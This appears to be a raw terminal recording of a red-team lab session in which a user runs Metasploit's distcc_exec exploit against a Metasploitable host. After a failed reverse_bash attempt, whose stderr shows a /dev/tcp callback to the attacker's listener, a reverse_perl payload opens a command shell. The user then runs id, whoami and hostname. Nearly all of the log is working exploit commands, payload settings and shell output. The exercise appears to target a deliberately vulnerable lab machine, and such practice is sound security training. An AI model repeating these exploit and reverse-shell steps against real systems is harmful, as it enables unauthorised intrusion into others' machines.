@@ -1,0 +1,80 @@
+Script started on 2026-12-07 22:53:02+00:00 [TERM="xterm" TTY="/dev/pts/1" COLUMNS="205" LINES="48"]
+[?2004h]0;root@kali-redteam: /workspace[;94m┌──([1;31mroot㉿kali-redteam[;94m)-[[0;1m/workspace[;94m]
+[;94m└─[1;31m#[0m [;94m└─[1;31m#[0m [7mmsfconsole[27m[C[C[C[Cmsfconsole[C
+[?2004lMetasploit tip: Use the edit command to open the currently active module 
+in your editor
+[*] Starting the Metasploit Framework console.../[*] Starting the Metasploit Framework console...-[*] Starting the Metasploit Framework console...\[*] starting the Metasploit Framework console...|[*] STarting the Metasploit Framework console.../[*] StArting the Metasploit Framework console...-                                                  
+[0m[36m  [37m+-------------------------------------------------------+
+  [37m|  METASPLOIT by Rapid7                                 |
+  [37m+---------------------------+---------------------------+
+  [37m|      [34m__________________   [37m|                           |
+  [37m|  [33m==c[34m(______([33mo[34m(______(_[33m()  [37m| [32m|""""""""""""|======[[31m***  [37m|
+  [37m|             [34m)[33m=[34m\           [37m| [32m|  [37mEXPLOIT   [32m\            [37m|
+  [37m|            [34m// \\          [37m| [32m|_____________\_______    [37m|
+  [37m|           [34m//   \\         [37m| [32m|==[[37mmsf >[32m]============\   [37m|
+  [37m|          [34m//     \\        [37m| [32m|______________________\  [37m|
+  [37m|         [34m// [37mRECON [34m\\       [37m| [32m\(@)(@)(@)(@)(@)(@)(@)/   [37m|
+  [37m|        [34m//         \\      [37m|  [32m*********************    [37m|
+  [37m+---------------------------+---------------------------+
+  [37m|      o O o                |        [33m\'\/\/\/'/         [37m|
+  [37m|              o O          |         [33m)[37m======[33m(          [37m|
+  [37m|                 o         |       [33m.'  [37mLOOT  [33m'.        [37m|
+  [37m| [31m|^^^^^^^^^^^^^^|l[31m___      [37m|      [33m/    [32m_||__   [33m\       [37m|
+  [37m| [31m|    [37mPAYLOAD     [31m|[37m""\[31m___, [37m|     [33m/    [32m(_||_     [33m\      [37m|
+  [37m| [31m|________________|__|)__| [37m|    [33m|     [32m__||_)     [33m|     [37m|
+  [37m| [31m|(@)(@)"""**|(@)(@)**|(@) [37m|    [33m"       [32m||       [33m"     [37m|
+  [37m|  [33m= = = = = = = = = = = =  [37m|     [33m'--------------'      [37m|
+  [37m+---------------------------+---------------------------+[0m
+[0m
+
+       =[ [33mmetasploit v6.5.9-dev[0m                                 ]
++ -- --=[ 2,720 exploits - 1,371 auxiliary - 2,651 payloads     ]
++ -- --=[ 436 post - 57 encoders - 14 nops - 13 evasion         ]
+
+Metasploit Documentation: https://docs.metasploit.com/
+The Metasploit Framework is a Rapid7 Open Source Project
+
+[?1034h[4mmsf[0m [0m> use exploit/unix/misc/distcc_exec7[K
+[0m[1m[34m[*][0m No payload configured, defaulting to cmd/unix/reverse_bash
+[4mmsf[0m exploit([1m[31munix/misc/distcc_exec[0m) [0m> set RHOSTS 172.28.0.10
+[0mRHOSTS => 172.28.0.10
+[4mmsf[0m exploit([1m[31munix/misc/distcc_exec[0m) [0m> set RPORT 3632
+[0mRPORT => 3632
+[4mmsf[0m exploit([1m[31munix/misc/distcc_exec[0m) [0m> set LHOST 172.28.0.20
+[0mLHOST => 172.28.0.20
+[4mmsf[0m exploit([1m[31munix/misc/distcc_exec[0m) [0m> set LPORT 4444
+[0mLPORT => 4444
+[4mmsf[0m exploit([1m[31munix/misc/distcc_exec[0m) [0m> expol[K[Kloit
+[0m[1m[34m[*][0m Started reverse TCP handler on 172.28.0.20:4444 
+[1m[34m[*][0m 172.28.0.10:3632 - stderr: bash: 219: Bad file descriptor
+[1m[34m[*][0m 172.28.0.10:3632 - stderr: bash: /dev/tcp/172.28.0.20/4444: No such file or directory
+[1m[34m[*][0m 172.28.0.10:3632 - stderr: bash: 219: Bad file descriptor
+[1m[34m[*][0m Exploit completed, but no session was created.
+[4mmsf[0m exploit([1m[31munix/misc/distcc_exec[0m) [0m> set PAYLOAD cmd/unix/reverse_perl
+[0mPAYLOAD => cmd/unix/reverse_perl
+[4mmsf[0m exploit([1m[31munix/misc/distcc_exec[0m) [0m> exploot
+[0m[1m[31m[-][0m Unknown command: exploot. Did you mean [32mexploit[0m? Run the [32mhelp[0m command for more details.
+[4mmsf[0m exploit([1m[31munix/misc/distcc_exec[0m) [0m> exploit
+[0m[1m[34m[*][0m Started reverse TCP handler on 172.28.0.20:4444 
+[1m[34m[*][0m Command shell session 1 opened (172.28.0.20:4444 -> 172.28.0.10:52002) at 2026-12-07 22:55:11 +0000
+
+[0mid
+uid=1(daemon) gid=1(daemon) groups=1(daemon)
+whom ami
+daemon
+hostname
+metasploitable
+exit
+exit
+exit
+^C
+Abort session 1? [y/N]  y
+
+[1m[34m[*][0m 172.28.0.10 - Command shell session 1 closed.  Reason: User exit
+[4mmsf[0m exploit([1m[31munix/misc/distcc_exec[0m) [0m> exit
+[0m
+[?2004h]0;root@kali-redteam: /workspace[;94m┌──([1;31mroot㉿kali-redteam[;94m)-[[0;1m/workspace[;94m]
+[;94m└─[1;31m#[0m [;94m└─[1;31m#[0m e[;94m└─[1;31m#[0m [Cx[;94m└─[1;31m#[0m [C[Cit
+[?2004lexit
+
+Script done on 2026-12-07 22:55:52+00:00 [COMMAND_EXIT_CODE="0"]
